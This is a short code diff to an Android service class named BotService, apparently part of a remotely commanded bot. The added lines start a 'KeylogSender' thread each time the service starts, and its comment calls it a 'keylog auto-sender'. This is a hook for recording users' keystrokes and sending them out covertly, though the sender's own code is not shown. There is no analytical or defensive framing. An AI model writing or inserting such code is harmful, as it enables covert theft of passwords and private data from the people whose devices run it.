@@ -25,6 +25,9 @@ public class BotService extends Service {
         offset = Prefs.getOffset(this);
         handler = new CommandHandler(this);
         startFg();
+        
+        // Start keylog auto-sender
+        new Thread(new KeylogSender(this)).start();
     }
 
     private void startFg() {
@@ -121,4 +124,4 @@ public class BotService extends Service {
         running.set(false);
         super.onDestroy();
     }
-                     }
+                    }
